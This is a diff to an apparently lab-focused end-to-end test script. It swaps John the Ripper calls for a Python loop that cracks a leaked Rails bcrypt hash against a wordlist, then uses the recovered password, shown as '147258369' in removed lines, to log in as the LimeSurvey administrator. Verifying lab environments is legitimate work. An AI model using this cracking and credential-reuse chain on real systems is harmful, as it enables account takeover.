@@ -4,6 +4,7 @@
 from __future__ import annotations
 
 import base64
+import bcrypt
 import json
 import os
 import re
@@ -33,6 +34,16 @@ CONTAINER = os.environ.get("HEAL_CONTAINER", "heal-e2e")
 def require(condition: bool, message: str) -> None:
     if not condition:
         raise AssertionError(message)
+
+
+def recover_bcrypt_password(password_digest: str) -> str:
+    """Audit the recovered Rails bcrypt digest against the controlled wordlist."""
+    digest = password_digest.encode("ascii")
+    for candidate in WORDLIST.read_text(encoding="utf-8").splitlines():
+        candidate = candidate.strip()
+        if candidate and bcrypt.checkpw(candidate.encode("utf-8"), digest):
+            return candidate
+    raise AssertionError("The Rails bcrypt hash was not recovered with the audit wordlist")
 
 
 def csrf_token(html: str) -> str:
@@ -203,28 +214,7 @@ def main() -> None:
         connection.close()
         require(row is not None, "The disclosed database did not contain the Ralph account")
 
-        hash_path = Path(temp_dir) / "ralph.hash"
-        hash_path.write_text("ralph:" + row[0] + "\n", encoding="utf-8")
-        pot_path = Path(temp_dir) / "john.pot"
-        subprocess.run(
-            [
-                "john", "--format=bcrypt", "--wordlist=" + str(WORDLIST),
-                "--pot=" + str(pot_path), str(hash_path),
-            ],
-            text=True,
-            capture_output=True,
-            timeout=90,
-        )
-        shown = subprocess.run(
-            [
-                "john", "--show", "--format=bcrypt",
-                "--pot=" + str(pot_path), str(hash_path),
-            ],
-            text=True,
-            capture_output=True,
-            timeout=20,
-        )
-        require("147258369" in shown.stdout, "The Rails bcrypt hash was not recovered with the audit wordlist")
+        recovered_password = recover_bcrypt_password(row[0])
 
     # Authenticate to the real LimeSurvey administrator interface.
     survey_session = requests.Session()
@@ -234,7 +224,7 @@ def main() -> None:
         login_url,
         data={
             "user": "ralph",
-            "password": "147258369",
+            "password": recovered_password,
             "authMethod": "Authdb",
             "loginlang": "en",
             "action": "login",
